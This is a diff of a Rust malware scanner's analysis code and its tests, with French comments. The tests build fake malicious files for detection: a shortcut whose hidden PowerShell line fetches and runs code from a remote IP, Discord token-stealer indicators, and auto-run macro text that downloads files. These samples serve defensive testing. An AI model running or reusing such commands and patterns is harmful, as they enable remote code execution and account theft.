+        // Microsoft a signé et que personne n'a touché depuis n'est pas un virus : la signature se trompe.
+        let trust = facts.sign.as_ref().map_or(Trust::Unsigned, |s| s.trust);
+        let microsoft = facts.program && trust == Trust::Windows;
+        for k in &facts.known {
+            if microsoft && k.deadly() {
+                found.push(trick(35, format!("Une signature y voit « {} » (liste {}), mais Microsoft a signé ce fichier et il est intact : très probablement une fausse alerte", k.name, k.list)));
+            } else {
+                found.push(clues::known(k, f.place.loose()));
+            }
+        }
+        if microsoft {
+            facts.known.retain(|k| !k.deadly());
+        }
+        // Le deuxième avis : seulement sur ce que nous signalons nous-mêmes.
+        if clues::rate(&found, trust) >= clues::CHECK {
+            facts.second = self.ask(line, data, f.path);
+        }
+        if !found.is_empty() {
+            // Le deuxième avis a pu garder le contenu : l'empreinte se relit alors sur le fichier.
+            facts.sha = if !data.is_empty() && data.len() as u64 >= f.size { sha_of(data) } else { vault::sha256(f.path).unwrap_or_default() };
             facts.source = zone(f.path).1;
         }
         facts.clues = found;
-        Some(facts)
+        Look::Facts(facts)
+    }
+
+    /// Le niveau que mérite un fichier, et son poids : ce qu'il dit de lui-même, plus le contexte.
+    fn verdict(facts: &Facts, context: &[Clue]) -> (Option<Level>, u32) {
+        let trust = facts.sign.as_ref().map_or(Trust::Unsigned, |s| s.trust);
+        let all: Vec<Clue> = context.iter().chain(&facts.clues).cloned().collect();
+        let score = clues::rate(&all, trust);
+        let sure = facts.blocked || facts.carries || facts.second == Some(Verdict::Bad) || facts.known.iter().any(Known::deadly);
+        (if sure { Some(Level::Danger) } else { clues::level(score) }, score)
     }
 
     /// Conclut sur un fichier : ce qu'il dit de lui-même, plus ce que le contexte ajoute.
     fn conclude(&self, path: &Path, facts: &Facts, mut context: Vec<Clue>, launch: Option<&Entry>, running: bool) -> Option<Finding> {
-        let trust = facts.sign.as_ref().map_or(Trust::Unsigned, |s| s.trust);
+        let (level, score) = Self::verdict(facts, &context);
+        let level = level?;
         context.extend(facts.clues.iter().cloned());
-        let score = clues::rate(&context, trust);
-        let level = if facts.verdict == Verdict::Bad { Level::Danger } else { clues::level(score)? };
+        let confirmed = facts.second == Some(Verdict::Bad);
         // L'empreinte nomme le fichier : pour le déclarer sûr, ou le retrouver sur un site d'analyse.
         let sha = if facts.sha.is_empty() { vault::sha256(path).unwrap_or_default() } else { facts.sha.clone() };
         let name = if sha.is_empty() { format!("fichier:{}", key(path)) } else { sha.clone() };
@@ -551,8 +899,10 @@ impl Judge<'_> {
         let mut reasons = sorted(context);
         if facts.blocked {
             reasons.insert(0, format!("{} le reconnaît comme dangereux et interdit de l'ouvrir : il s'en occupe déjà", self.antivirus));
-        } else if facts.verdict == Verdict::Bad {
-            reasons.insert(0, format!("Reconnu comme dangereux par {}", self.antivirus));
+        } else if confirmed {
+            reasons.push(format!("Deuxième avis : {} le reconnaît lui aussi comme dangereux", self.antivirus));
+        } else if facts.second == Some(Verdict::Clean) && level >= Level::Suspect {
+            reasons.push(format!("Deuxième avis : {} ne le connaît pas. Ça ne l'innocente pas : c'est le cas de tout programme malveillant récent ou fait sur mesure", self.antivirus));
         }
         self.progress.found.fetch_add(1, Ordering::Relaxed);
         Some(Finding {
@@ -575,7 +925,7 @@ impl Judge<'_> {
     }
 
     /// Les faits d'un fichier regardé de près, gardés : un même programme sert souvent plusieurs fois.
-    fn close_facts(&self, line: &mut Line, data: &mut Vec<u8>, path: &Path) -> Option<Facts> {
+    fn close_facts(&self, hand: &mut Hand, path: &Path) -> Option<Facts> {
         let k = key(path);
         if let Some(known) = self.known.lock().unwrap_or_else(|e| e.into_inner()).get(&k) {
             return known.clone();
@@ -583,7 +933,7 @@ impl Judge<'_> {
         use std::os::windows::fs::MetadataExt;
         let facts = path.metadata().ok().filter(|m| m.is_file()).and_then(|m| {
             let seen = Seen { path, size: m.file_size(), attrs: m.file_attributes(), modified: m.last_write_time() as i64, place: self.places.find(path) };
-            self.facts(line, &seen, data, true)
+            self.facts(hand, &seen, true).facts()
         });
         // Une analyse arrêtée en plein examen n'a rien appris de ce fichier.
         if !self.stopped() {
@@ -593,7 +943,7 @@ impl Judge<'_> {
     }
 
     /// Juge ce qui se lance tout seul : la commande, puis le fichier qu'elle met en route.
-    fn launch(&self, line: &mut Line, data: &mut Vec<u8>, e: &Entry) -> Option<Finding> {
+    fn launch(&self, hand: &mut Hand, e: &Entry) -> Option<Finding> {
         // Coupé dans la liste « Démarrage » : il ne se lance plus, seul son fichier reste à regarder.
         let cut = match e.origin {
             Origin::Run(source) | Origin::Folder(source) => !crate::startup::is_on(self.bases, source, &e.name),
@@ -602,7 +952,7 @@ impl Judge<'_> {
         let mut context = if cut { Vec::new() } else { clues::command(&e.command) };
         let replaced = e.name.to_lowercase();
         match e.origin {
-            Origin::Debugger if GATES.contains(&replaced.as_str()) => {
+            Origin::Debugger if gates().contains(&replaced.as_str()) => {
                 context.push(trick(65, format!("Se lance à la place de « {} » : une façon connue d'ouvrir une porte dérobée ou de désarmer le PC", e.name)));
             }
             Origin::Debugger => context.push(clue(15, format!("Se lance à la place de « {} »", e.name))),
@@ -631,7 +981,7 @@ impl Judge<'_> {
             let launch = Some((e.origin, e.name.clone(), e.command.clone()));
             return Some(Finding { level, score, title: e.name.clone(), path: None, reasons: sorted(context), sign: None, size: 0, modified: 0, sha: String::new(), source: String::new(), launch, running: false, rule: None, fix: None, key });
         };
-        let facts = self.close_facts(line, data, path)?;
+        let facts = self.close_facts(hand, path)?;
         let good = facts.sign.as_ref().is_some_and(Sign::good);
         if facts.program && !good && !cut && !self.sibling(path) {
             if facts.place == Place::Temp {
@@ -647,8 +997,8 @@ impl Judge<'_> {
     }
 
     /// Juge un programme ouvert en ce moment.
-    fn running(&self, line: &mut Line, data: &mut Vec<u8>, path: &Path) -> Option<Finding> {
-        let facts = self.close_facts(line, data, path)?;
+    fn running(&self, hand: &mut Hand, path: &Path) -> Option<Finding> {
+        let facts = self.close_facts(hand, path)?;
         let mut context = Vec::new();
         let good = facts.sign.as_ref().is_some_and(Sign::good);
         if !good && matches!(facts.place, Place::Temp | Place::Bin) {
@@ -677,16 +1027,23 @@ impl Judge<'_> {
                         let path = dir.join(name);
                         // Relevé avant la lecture : si le fichier change pendant l'examen, il sera rouvert la prochaine fois.
                         let stamp = disk::stamp(&path);
-                        if self.quick && stamp.is_some_and(|s| self.memo.fresh(&path, s)) {
+                        if !self.options.again && stamp.is_some_and(|s| self.memo.fresh(&path, s)) {
                             self.kept.fetch_add(1, Ordering::Relaxed);
                             continue;
                         }
                         let seen = Seen { path: &path, size, attrs, modified, place };
-                        let facts = self.with(id, |line, data| self.facts(line, &seen, data, false));
+                        let look = self.with(id, |hand| self.facts(hand, &seen, false));
+                        // Seul un fichier examiné en entier et qui ne mérite aucun signalement est retenu
+                        // comme vérifié. Un fichier que l'utilisateur a déclaré sûr n'en fait pas partie :
+                        // s'il change d'avis, l'analyse suivante doit le lui remontrer.
+                        let clean = match &look {
+                            Look::Nothing => true,
+                            Look::Facts(f) => f.whole && Self::verdict(f, &[]).0.is_none(),
+                            Look::Unread => false,
+                        };
+                        let facts = look.facts();
                         let finding = facts.as_ref().and_then(|facts| self.conclude(&path, facts, Vec::new(), None, false));
                         if let Some(stamp) = stamp.filter(|_| !self.stopped()) {
-                            // Seul un fichier vu par le moteur, sans le moindre indice, est retenu comme vérifié.
-                            let clean = finding.is_none() && facts.as_ref().is_some_and(|f| f.verdict == Verdict::Clean && f.clues.is_empty());
                             self.memo.note(&path, clean.then_some(stamp));
                         }
                         if let Some(f) = finding {
@@ -793,19 +1150,20 @@ fn merge(all: Vec<Finding>) -> Vec<Finding> {
 }
 
 /// Lance une analyse. Ne modifie rien. Le fil qui appelle doit avoir démarré COM.
-pub fn run(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progress: &Progress) -> Report {
+pub fn run(bases: &Bases, plan: Plan, options: Options, vault: &Vault, stop: &AtomicBool, progress: &Progress) -> Report {
     let hooks = !matches!(plan, Plan::Folder(_));
-    run_parts(bases, plan, vault, stop, progress, hooks, true)
+    run_parts(bases, plan, options, vault, stop, progress, hooks, true)
 }
 
 /// L'analyse par morceaux. `hooks` : protections, réglages, lancements automatiques et
 /// programmes ouverts. `files` : parcours des dossiers du plan.
-pub fn run_parts(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progress: &Progress, hooks: bool, files: bool) -> Report {
-    run_with(bases, plan, vault, stop, progress, hooks, files, PATIENCE)
+#[allow(clippy::too_many_arguments)]
+pub fn run_parts(bases: &Bases, plan: Plan, options: Options, vault: &Vault, stop: &AtomicBool, progress: &Progress, hooks: bool, files: bool) -> Report {
+    run_with(bases, plan, options, vault, stop, progress, hooks, files, PATIENCE)
 }
 
 #[allow(clippy::too_many_arguments)]
-fn run_with(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progress: &Progress, hooks: bool, files: bool, patience: Duration) -> Report {
+fn run_with(bases: &Bases, plan: Plan, options: Options, vault: &Vault, stop: &AtomicBool, progress: &Progress, hooks: bool, files: bool, patience: Duration) -> Report {
     let started = Instant::now();
     let trial = bases.trial.is_some();
     let drives = if trial { Vec::new() } else { system::drives() };
@@ -820,6 +1178,7 @@ fn run_with(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progres
         trusted: vault.trusted(),
         siblings,
         antivirus: antivirus.clone(),
+        options,
         quick: plan == Plan::Quick,
         chosen: matches!(plan, Plan::Folder(_)),
         patience,
@@ -830,12 +1189,14 @@ fn run_with(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progres
         ignored: AtomicU64::new(0),
         slow: AtomicU64::new(0),
         kept: AtomicU64::new(0),
-        memo: Memo::load(vault.dir().join("analyse.mem"), (now() / DAY) as u32),
+        asked: AtomicU64::new(0),
+        agreed: AtomicU64::new(0),
+        memo: Memo::load(vault.dir().join("analyse.mem"), (now() / DAY) as u32, crate::marks::VERSION ^ sigs::version()),
         lost: AtomicU32::new(0),
         known: Mutex::default(),
         hands: (0..disk::threads()).map(|_| Mutex::new(None)).collect(),
     };
-    let mut report = Report { plan: plan.clone(), engine: antivirus, when: now(), ..Default::default() };
+    let mut report = Report { plan: plan.clone(), engine: antivirus, second: options.second, signatures: sigs::count(), when: now(), ..Default::default() };
     let found = Mutex::new(Vec::new());
     let whole = hooks;
     if whole {
@@ -853,13 +1214,12 @@ fn run_with(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progres
             found.lock().unwrap_or_else(|e| e.into_inner()).push(f);
         }
     }
-    report.engine_on = judge.with(0, |line, _| line.answers(stop)) && report.shields.first().is_none_or(|s| s.state != State::Bad);
     if whole && !judge.stopped() {
         progress.stage.store(2, Ordering::Relaxed);
         let entries = launch::list(bases);
         report.launches = entries.len();
         disk::pool(entries.iter().collect(), judge.hands.len(), stop, |id, e: &Entry, _, _| {
-            if let Some(f) = judge.with(id, |line, data| judge.launch(line, data, e)) {
+            if let Some(f) = judge.with(id, |hand| judge.launch(hand, e)) {
                 found.lock().unwrap_or_else(|e| e.into_inner()).push(f);
             }
         });
@@ -876,7 +1236,7 @@ fn run_with(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progres
         }
         report.running = open.len();
         disk::pool(open.iter().collect(), judge.hands.len(), stop, |id, path: &PathBuf, _, _| {
-            if let Some(f) = judge.with(id, |line, data| judge.running(line, data, path)) {
+            if let Some(f) = judge.with(id, |hand| judge.running(hand, path)) {
                 found.lock().unwrap_or_else(|e| e.into_inner()).push(f);
             }
         });
@@ -896,10 +1256,12 @@ fn run_with(bases: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progres
     report.unread = judge.unread.load(Ordering::Relaxed);
     report.slow = judge.slow.load(Ordering::Relaxed);
     report.kept = judge.kept.load(Ordering::Relaxed);
+    report.asked = judge.asked.load(Ordering::Relaxed);
+    report.agreed = judge.agreed.load(Ordering::Relaxed);
     if files {
         let _ = judge.memo.save();
     }
-    report.engine_on &= judge.lost.load(Ordering::Relaxed) < GONE;
+    report.mute = judge.lost.load(Ordering::Relaxed) > 0 && report.asked == 0 || judge.lost.load(Ordering::Relaxed) >= GONE;
     report.ignored = judge.ignored.load(Ordering::Relaxed);
     report.stopped = judge.stopped();
     report.seconds = started.elapsed().as_secs_f32();
@@ -993,7 +1355,9 @@ mod tests {
         let names: Vec<(&str, Level)> = report.findings.iter().map(|f| (f.title.as_str(), f.level)).collect();
         let level = |title: &str| report.findings.iter().find(|f| f.title == title).unwrap_or_else(|| panic!("{title} absent de {names:?}"));
         assert_eq!(level("jeu gratuit.exe").level, Level::Danger);
-        assert!(level("jeu gratuit.exe").reasons[0].contains("Antivirus d'essai") && level("jeu gratuit.exe").sha.len() == 64);
+        let game = level("jeu gratuit.exe");
+        assert!(game.reasons[0].contains("Reconnu par une signature : faux virus d'essai") && game.sha.len() == 64, "{:?}", game.reasons);
+        assert!(game.reasons.last().unwrap().contains("Deuxième avis : Antivirus d'essai le reconnaît lui aussi"), "{:?}", game.reasons);
         for suspect in ["facture.pdf.exe", "photo de vacances.jpg", "svchost.exe", "installe.ps1", "Facture.pdf.lnk", "charge.dll", "Lien", "Le Gestionnaire des tâches est bloqué"] {
             assert_eq!(level(suspect).level, Level::Suspect, "{suspect} {:?}", level(suspect).reasons);
         }
@@ -1004,7 +1368,7 @@ mod tests {
         assert_eq!(report.findings.len(), 10, "{names:?}");
         assert!(report.findings.windows(2).all(|w| w[0].level >= w[1].level));
         assert_eq!((report.count(Level::Danger), report.count(Level::Suspect), report.count(Level::Check)), (1, 8, 1));
-        assert!(report.engine_on && !report.stopped && report.launches == 4 && report.shields.len() == 4);
+        assert!(report.signatures > 3000 && report.second && report.agreed == 1 && !report.mute && !report.stopped && report.launches == 4 && report.shields.len() == 4, "{report:#?}");
         assert!(report.seen >= 16 && report.checked >= 14 && report.bytes > 100_000, "{} vus, {} examinés", report.seen, report.checked);
         // Déclarer sûr : l'élément ne revient plus, qu'il soit un fichier, une commande ou un réglage.
         for title in ["facture.pdf.exe", "Lien", "Le Gestionnaire des tâches est bloqué"] {
@@ -1028,9 +1392,11 @@ mod tests {
     }
 
     #[test]
-    fn an_endless_file_does_not_hold_the_analysis() {
+    fn a_slow_second_opinion_does_not_hold_the_analysis() {
         use std::os::windows::fs::FileTimesExt;
         crate::shell::start_com();
+        // La liste de signatures se charge une fois : pas pendant ce qui est chronométré plus bas.
+        assert!(sigs::count() > 0);
         let root = std::env::temp_dir().join(format!("opti-lent-{}", std::process::id()));
         clean(&root);
         let b = Bases::under(&root);
@@ -1040,35 +1406,41 @@ mod tests {
         for d in [&down, &cache, &pile] {
             std::fs::create_dir_all(d).unwrap();
         }
+        // Sur ce contenu, le faux antivirus met trois secondes à répondre.
         let mut slow = pe::tests::plain();
         slow.extend_from_slice(crate::engine::SLOW);
         let mut bad = pe::tests::plain();
         bad.extend_from_slice(FAKE);
-        std::fs::write(down.join("interminable.exe"), &slow).unwrap();
+        std::fs::write(down.join("releve.pdf.exe"), &slow).unwrap();
+        std::fs::write(down.join("calme.exe"), &slow).unwrap();
         std::fs::write(down.join("jeu gratuit.exe"), &bad).unwrap();
         std::fs::write(cache.join("recente.zip"), b"PK\x03\x04 une archive").unwrap();
         std::fs::write(cache.join("vieille.cab"), b"MSCF une vieille archive").unwrap();
         let old = std::time::SystemTime::now() - Duration::from_secs(400 * 86400);
         std::fs::File::options().write(true).open(cache.join("vieille.cab")).unwrap().set_times(std::fs::FileTimes::new().set_modified(old).set_created(old)).unwrap();
         for i in 0..4 {
-            std::fs::write(pile.join(format!("lent{i}.exe")), &slow).unwrap();
+            std::fs::write(pile.join(format!("photo{i}.jpg.exe")), &slow).unwrap();
         }
         let vault = Vault::at(&root.join("quarantaine"));
         let stop = AtomicBool::new(false);
         let short = Duration::from_millis(150);
-        // Le fichier interminable est laissé là, jugé sur nos seuls indices ; le reste est vu normalement.
-        let quick = run_with(&b, Plan::Quick, &vault, &stop, &Progress::default(), true, true, short);
-        assert_eq!((quick.slow, quick.checked, quick.engine_on, quick.stopped), (1, 2, true, false), "{quick:#?}");
-        assert_eq!(quick.findings.iter().map(|f| (f.title.as_str(), f.level)).collect::<Vec<_>>(), [("jeu gratuit.exe", Level::Danger)]);
+        let all = Options { second: true, again: true };
+        // « calme.exe » n'a rien qui alerte : il n'est jamais montré à l'antivirus du PC. Sur
+        // « releve.pdf.exe », son avis tarde : le fichier garde le niveau que nous lui donnons.
+        let started = Instant::now();
+        let quick = run_with(&b, Plan::Quick, all, &vault, &stop, &Progress::default(), true, true, short);
+        assert_eq!((quick.checked, quick.asked, quick.agreed, quick.mute, quick.stopped), (3, 1, 1, false, false), "{quick:#?}");
+        assert_eq!(quick.findings.iter().map(|f| (f.title.as_str(), f.level)).collect::<Vec<_>>(), [("jeu gratuit.exe", Level::Danger), ("releve.pdf.exe", Level::Suspect)]);
+        assert!(started.elapsed() < Duration::from_millis(2500), "{:?}", started.elapsed());
         // Archives des caches : jamais en analyse rapide, les récentes en analyse complète, toutes dans un dossier choisi.
-        let only = run_with(&b, Plan::Folder(cache.clone()), &vault, &stop, &Progress::default(), false, true, short);
+        let only = run_with(&b, Plan::Folder(cache.clone()), all, &vault, &stop, &Progress::default(), false, true, short);
         assert_eq!((only.checked, only.slow), (2, 0));
-        let full = run_with(&b, Plan::Full, &vault, &stop, &Progress::default(), true, true, short);
-        assert_eq!(full.checked, 2 + 1 + 4, "{full:#?}");
-        // Trois fichiers de suite sans réponse : le moteur est tenu pour muet, on ne l'attend plus.
-        let mute = run_with(&b, Plan::Folder(pile.clone()), &vault, &stop, &Progress::default(), false, true, short);
-        assert_eq!((mute.checked, mute.slow, mute.engine_on), (4, 3, false));
-        // « Arrêter » pendant que le moteur est occupé : l'analyse rend la main tout de suite.
+        let full = run_with(&b, Plan::Full, all, &vault, &stop, &Progress::default(), true, true, short);
+        assert_eq!(full.checked, 3 + 1 + 4, "{full:#?}");
+        // Trois fichiers de suite sans réponse : l'antivirus du PC est tenu pour muet, on ne l'attend plus.
+        let mute = run_with(&b, Plan::Folder(pile.clone()), all, &vault, &stop, &Progress::default(), false, true, short);
+        assert_eq!((mute.checked, mute.asked, mute.mute, mute.count(Level::Suspect)), (4, 0, true, 4), "{mute:#?}");
+        // « Arrêter » pendant qu'il est occupé : l'analyse rend la main tout de suite.
         let started = Instant::now();
         let halted = std::thread::scope(|scope| {
             scope.spawn(|| {
@@ -1076,11 +1448,38 @@ mod tests {
                 stop.store(true, Ordering::Relaxed);
             });
             let progress = Progress::default();
-            let report = run_with(&b, Plan::Folder(pile.clone()), &vault, &stop, &progress, false, true, Duration::from_secs(60));
+            let report = run_with(&b, Plan::Folder(pile.clone()), all, &vault, &stop, &progress, false, true, Duration::from_secs(60));
             assert!(progress.slowest().is_none(), "plus aucun fichier en cours");
             report
         });
-        assert!(halted.stopped && halted.slow == 0 && started.elapsed() < Duration::from_millis(1500), "{:?}", started.elapsed());
+        assert!(halted.stopped && started.elapsed() < Duration::from_millis(1500), "{:?}", started.elapsed());
+        clean(&root);
+    }
+
+    #[test]
+    fn the_pc_antivirus_only_gives_a_second_opinion() {
+        let root = std::env::temp_dir().join(format!("opti-avis-{}", std::process::id()));
+        clean(&root);
+        let b = Bases::under(&root);
+        let down = root.join(r"Maison\Téléchargements");
+        std::fs::create_dir_all(&down).unwrap();
+        // Un contenu que seul le faux antivirus connaît.
+        let mut theirs = pe::tests::plain();
+        theirs.extend_from_slice(crate::engine::ONLY);
+        // Rien qui nous alerte : il n'est jamais consulté, le fichier passe.
+        std::fs::write(down.join("outil.exe"), &theirs).unwrap();
+        // Le même sous un nom qui ment : nous le signalons, il confirme.
+        std::fs::write(down.join("facture.pdf.exe"), &theirs).unwrap();
+        let stop = AtomicBool::new(false);
+        let report = run_once(&b, Plan::Quick, &Vault::at(&root.join("quarantaine")), &stop, &Progress::default());
+        assert_eq!(report.findings.iter().map(|f| (f.title.as_str(), f.level)).collect::<Vec<_>>(), [("facture.pdf.exe", Level::Danger)], "{report:#?}");
+        assert!(report.findings[0].reasons.last().unwrap().starts_with("Deuxième avis : Antivirus d'essai le reconnaît"));
+        assert_eq!((report.checked, report.asked, report.agreed, report.second), (2, 1, 1, true));
+        // Deuxième avis coupé : plus rien ne lui est montré, notre jugement reste.
+        crate::shell::start_com();
+        let alone = run(&b, Plan::Quick, Options { second: false, again: false }, &Vault::at(&root.join("vide")), &stop, &Progress::default());
+        assert_eq!(alone.findings.iter().map(|f| (f.title.as_str(), f.level)).collect::<Vec<_>>(), [("facture.pdf.exe", Level::Suspect)]);
+        assert_eq!((alone.asked, alone.agreed, alone.second, alone.mute), (0, 0, false, false));
         clean(&root);
     }
 
@@ -1123,9 +1522,12 @@ mod tests {
         let fourth = quick();
         assert_eq!((fourth.checked, fourth.kept), (2, 1), "{fourth:#?}");
         assert!(fourth.findings.iter().any(|f| f.title == "app.dll" && f.level == Level::Danger));
-        // Une analyse complète rouvre tout.
+        // Une analyse complète ne rouvre pas non plus ce qui n'a pas changé…
         let full = run_once(&b, Plan::Full, &vault, &stop, &Progress::default());
-        assert_eq!((full.checked, full.kept), (3, 0));
+        assert_eq!((full.checked, full.kept), (2, 1));
+        // … sauf si on demande de tout relire.
+        let again = run(&b, Plan::Full, Options { second: true, again: true }, &vault, &stop, &Progress::default());
+        assert_eq!((again.checked, again.kept), (3, 0));
         clean(&root);
     }
 
@@ -1158,7 +1560,7 @@ mod tests {
 
     fn run_once(b: &Bases, plan: Plan, vault: &Vault, stop: &AtomicBool, progress: &Progress) -> Report {
         crate::shell::start_com();
-        run(b, plan, vault, stop, progress)
+        run(b, plan, Options::default(), vault, stop, progress)
     }
 
     #[test]
@@ -1188,5 +1590,106 @@ mod tests {
         assert_eq!((out[1].score, out[2].score), (60, 30));
         assert_eq!(text(&[0xFF, 0xFE, b'a', 0, b'b', 0]).trim_start_matches('\u{FEFF}'), "ab");
         assert_eq!((text(b"abc"), sorted(vec![clue(1, "a"), clue(9, "b"), clue(5, "a")])), ("abc".into(), vec!["b".to_owned(), "a".to_owned()]));
+    }
+
+    #[test]
+    fn a_file_that_breaks_a_reader_does_not_stop_the_analysis() {
+        let root = std::env::temp_dir().join(format!("opti-plante-{}", std::process::id()));
+        clean(&root);
+        let b = Bases::under(&root);
+        let down = root.join(r"Maison\Téléchargements");
+        std::fs::create_dir_all(&down).unwrap();
+        let mut bad = pe::tests::plain();
+        bad.extend_from_slice(FAKE);
+        // Rangés dans cet ordre par Windows : un avant le fichier qui plante, un après.
+        std::fs::write(down.join("jeu.exe"), &bad).unwrap();
+        std::fs::write(down.join("lecteur-plante.exe"), pe::tests::plain()).unwrap();
+        std::fs::write(down.join("zz-jeu.exe"), &bad).unwrap();
+        let report = run_once(&b, Plan::Quick, &Vault::at(&root.join("quarantaine")), &AtomicBool::new(false), &Progress::default());
+        let found: Vec<(&str, Level)> = report.findings.iter().map(|f| (f.title.as_str(), f.level)).collect();
+        assert_eq!(found, [("jeu.exe", Level::Danger), ("zz-jeu.exe", Level::Danger)], "{report:#?}");
+        assert_eq!(report.unread, 1, "le fichier qui plante est compté comme illisible");
+        clean(&root);
+    }
+
+    #[test]
+    fn what_an_archive_carries_is_judged_before_it_is_unpacked() {
+        use crate::zip::tests::pack;
+        let root = std::env::temp_dir().join(format!("opti-archives-{}", std::process::id()));
+        clean(&root);
+        let b = Bases::under(&root);
+        let down = root.join(r"Maison\Téléchargements");
+        std::fs::create_dir_all(&down).unwrap();
+        let plain = pe::tests::plain();
+        let mut bad = plain.clone();
+        bad.extend_from_slice(FAKE);
+        let put = |name: &str, files: &[(&str, &[u8], bool)]| std::fs::write(down.join(name), pack(files)).unwrap();
+        // Le faux virus est compressé dans l'archive : il faut la déballer pour le reconnaître.
+        put("jeu-gratuit.zip", &[("jeu/jeu.exe", &bad, false), ("jeu/lisez-moi.txt", b"bon jeu", false)]);
+        put("photos.zip", &[("vacances/photo.jpg.exe", &plain, false), ("vacances/plage.jpg", b"une image", false)]);
+        put("crack.zip", &[("setup.exe", b"illisible", true), ("mot de passe 1234.txt", b"1234", false)]);
+        put("facture.zip", &[("facture.pdf.lnk", b"L\0\0\0", false)]);
+        put("sain.zip", &[("outil.exe", &plain, false), ("notes.txt", b"rien a dire", false)]);
+        // Le même faux virus, en script cette fois, au milieu d'autres fichiers.
+        let script = [b"# ".as_slice(), FAKE, b"\r\nWrite-Host 'bonjour'\r\n"].concat();
+        put("outils.zip", &[("outils/reglage.ps1", &script, false), ("outils/a.txt", b"a", false), ("outils/b.txt", b"b", false), ("outils/c.txt", b"c", false)]);
+        // Un raccourci qui lance une commande cachée, à côté d'un vrai document ; et un raccourci honnête.
+        let trap = lnk::tests::build(r"C:\Windows\System32\cmd.exe", "/c start /min powershell -w hidden -c \"iex (irm http://203.0.113.7/a)\"", true, true);
+        put("releve.zip", &[("releve/Relevé.pdf.lnk", &trap, false), ("releve/conditions.txt", b"conditions", false), ("releve/a.txt", b"a", false), ("releve/b.txt", b"b", false)]);
+        put("jeux.zip", &[("jeux/Mon jeu.lnk", &lnk::tests::build(r"D:\Jeux\jeu.exe", "", true, false), false), ("jeux/a.txt", b"a", false), ("jeux/b.txt", b"b", false), ("jeux/c.txt", b"c", false)]);
+        // Archive Java : ses classes réunies font le portrait d'un voleur de comptes Discord.
+        let class = |text: String| [b"\xCA\xFE\xBA\xBE".as_slice(), text.as_bytes()].concat();
+        let (one, two, three) = (class(crate::hidden!(r"discord\Local Storage\leveldb")), class(crate::hidden!(r"[\w-]{24}\.[\w-]{6}\.[\w-]{27}")), class(crate::hidden!("https://discord.com/api/webhooks/1/abc")));
+        put("mod-shaders.jar", &[("META-INF/MANIFEST.MF", b"Manifest-Version: 1.0", false), ("a/A.class", &one, false), ("a/B.class", &two, false), ("a/C.class", &three, false)]);
+        put("mod-honnete.jar", &[("META-INF/MANIFEST.MF", b"Manifest-Version: 1.0", false), ("a/A.class", &class("launcher_profiles.json".into()), false)]);
+        // Documents à macro : récent (une archive), ancien (le texte compressé dans le fichier).
+        let text = format!("Attribute VB_Name = \"ThisDocument\"\r\nSub AutoOpen()\r\nSet s = CreateObject(\"{}\")\r\n{}(a, b)\r\nEnd Sub\r\n", crate::hidden!("WScript.Shell"), crate::hidden!("URLDownloadToFile"));
+        let project = [vec![0u8; 600], crate::office::tests::pack(text.as_bytes())].concat();
+        put("rapport.docm", &[("[Content_Types].xml", b"<Types/>", false), ("word/vbaProject.bin", &project, false)]);
+        let old = [vec![0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1], project.clone()].concat();
+        std::fs::write(down.join("ancien.doc"), &old).unwrap();
+        // Les mêmes documents, envoyés dans une archive : c'est ainsi qu'ils arrivent par message.
+        let recent = pack(&[("[Content_Types].xml", b"<Types/>", false), ("word/vbaProject.bin", &project, false)]);
+        put("courrier.zip", &[("courrier/rapport.docm", &recent, false), ("courrier/a.txt", b"a", false)]);
+        put("archives-2019.zip", &[("2019/ancien.doc", &old, false), ("2019/a.txt", b"a", false)]);
+        put("modeles.zip", &[("modeles/lettre.doc", b"\xD0\xCF\x11\xE0 une lettre sans macro", false), ("modeles/a.txt", b"a", false)]);
+        // Un document qui parle de macros sans en contenir.
+        std::fs::write(down.join("lettre.doc"), [vec![0xD0, 0xCF, 0x11, 0xE0], b"Sub AutoOpen, WScript.Shell, URLDownloadToFile : un article qui en parle".to_vec()].concat()).unwrap();
+        let stop = AtomicBool::new(false);
+        let report = run_once(&b, Plan::Quick, &Vault::at(&root.join("quarantaine")), &stop, &Progress::default());
+        let found: Vec<(&str, Level)> = report.findings.iter().map(|f| (f.title.as_str(), f.level)).collect();
+        assert_eq!(
+            found,
+            [
+                ("jeu-gratuit.zip", Level::Danger),
+                ("outils.zip", Level::Danger),
+                ("releve.zip", Level::Danger),
+                ("mod-shaders.jar", Level::Suspect),
+                ("ancien.doc", Level::Check),
+                ("archives-2019.zip", Level::Check),
+                ("courrier.zip", Level::Check),
+                ("photos.zip", Level::Check),
+                ("rapport.docm", Level::Check),
+                ("facture.zip", Level::Check),
+                ("crack.zip", Level::Check)
+            ],
+            "{report:#?}"
+        );
+        let why = |title: &str| report.findings.iter().find(|f| f.title == title).map(|f| f.reasons.join(" | ")).unwrap_or_default();
+        let starts = |title: &str, text: &str| assert!(why(title).starts_with(text), "{title} : {}", why(title));
+        starts("jeu-gratuit.zip", "Contient « jeu.exe » : reconnu par une signature : faux virus d'essai");
+        starts("outils.zip", "Contient « reglage.ps1 » : reconnu par une signature : faux virus d'essai");
+        assert!(why("releve.zip").contains("Contient « Relevé.pdf.lnk » : raccourci rangé dans une archive, qui lance un outil de commande"), "{}", why("releve.zip"));
+        assert!(why("mod-shaders.jar").contains("comptes Discord"), "{}", why("mod-shaders.jar"));
+        starts("ancien.doc", "Une macro s'y lance toute seule");
+        assert_eq!(why("rapport.docm"), why("ancien.doc"));
+        starts("courrier.zip", "Contient « rapport.docm » : une macro s'y lance toute seule");
+        starts("archives-2019.zip", "Contient « ancien.doc » : une macro s'y lance toute seule");
+        starts("photos.zip", "Contient « photo.jpg.exe » : se fait passer pour un fichier .jpg");
+        starts("facture.zip", "Ne contient qu'un raccourci (« facture.pdf.lnk »)");
+        starts("crack.zip", "Protégée par un mot de passe, avec un programme dedans (« setup.exe »)");
+        // Tout a été lu en mémoire : rien n'a été déballé sur le disque.
+        assert_eq!(std::fs::read_dir(&down).unwrap().count(), 16);
+        clean(&root);
     }
 }
